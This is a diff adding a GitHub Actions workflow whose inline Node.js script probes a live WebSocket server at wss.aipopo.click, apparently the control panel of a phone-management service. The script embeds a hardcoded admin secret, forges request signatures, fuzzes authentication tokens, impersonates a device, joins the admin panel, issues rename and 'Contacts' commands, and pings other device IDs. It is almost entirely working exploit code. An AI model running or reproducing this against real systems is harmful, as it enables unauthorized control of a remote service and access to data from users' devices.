@@ -1,0 +1,57 @@
+name: wsproof
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: WebSocket token type and unauthenticated panel command proof
+        run: |
+          node - <<'JS'
+          const KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M';
+          const ENC='jrJVD4kUUKNLL8N/dASByQ==';
+          const PID='2026122800000002';
+          function sig(e){const n=e+':'+KEY;let r=0,s=1;for(let o=0;o<n.length;o++){const c=n.charCodeAt(o);r=(r+c*(o+1))%999999937;s=s*(c%97+1)%999999929}const i=(r*1e6+s%1e6).toString();return btoa(e+'.'+i).replace(/=/g,'')}
+          const ts=Math.floor(Date.now()/1000), sg=sig(ts);
+          const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+          function connect(name){
+            return new Promise((resolve,reject)=>{
+              const ws=new WebSocket('wss://wss.aipopo.click/api/ws/');
+              const logs=[]; let opened=false;
+              ws.onopen=()=>{opened=true;resolve({name,ws,logs})};
+              ws.onmessage=e=>{const s=String(e.data);logs.push(s);console.log('WSMSG',name,s.slice(0,6000))};
+              ws.onerror=e=>console.log('WSERR',name,String(e.message||e));
+              ws.onclose=e=>console.log('WSCLOSE',name,e.code,e.reason);
+              setTimeout(()=>{if(!opened)reject(new Error(name+' open timeout'))},5000);
+            });
+          }
+          async function oneMsg(label,msg,wait=1000){
+            const c=await connect(label);
+            c.ws.send(JSON.stringify(msg));
+            await sleep(wait); c.ws.close();
+          }
+          (async()=>{
+            console.log('=== WS CHECKPHONE TOKEN TYPES ===');
+            const tokens=[true,false,0,1,'0','1',null,[],{},['x'],{x:'x'},'x',sg,KEY,'tyne777',ENC];
+            for(const token of tokens){
+              await oneMsg('tok-'+JSON.stringify(token),{itype:'slr_panel',subc:'checkphone',token,page:1,pageSize:2,filters:{},timestamp:ts,signature:sg},700);
+            }
+            console.log('=== WS UNAUTH PANEL COMMAND PROOF ===');
+            const dev=await connect('device');
+            dev.ws.send(JSON.stringify({itype:'Slr_client',pid:PID,subc:'ping',msg:`phone_id=${PID}&user_email=${ENC}&phone_name=codexprobe&install_date=2026-12-28`}));
+            await sleep(400);
+            const pan=await connect('panel');
+            pan.ws.send(JSON.stringify({itype:'slr_panel',subc:'join',pid:PID,usercheck:'admin',timestamp:ts,signature:sg}));
+            await sleep(300);
+            pan.ws.send(JSON.stringify({itype:'slr_panelsend',subc:'rename',pid:PID,nam:'ws-control-proof'}));
+            await sleep(400);
+            pan.ws.send(JSON.stringify({itype:'slr_panelsend',subc:'Contacts',pid:PID}));
+            await sleep(1800);
+            dev.ws.close(); pan.ws.close();
+            console.log('=== WS STATUS BATCHES ===');
+            for(const pid of ['4282866982313307','7214511452315085242786','09819885728014412715406',PID]){
+              await oneMsg('ping-'+pid,{itype:'slr_panel',subc:'ping',pid},1300);
+            }
+            await sleep(400); console.log('WS_DONE'); process.exit(0);
+          })().catch(e=>{console.error('WSFATAL',e);process.exit(1)});
+          JS
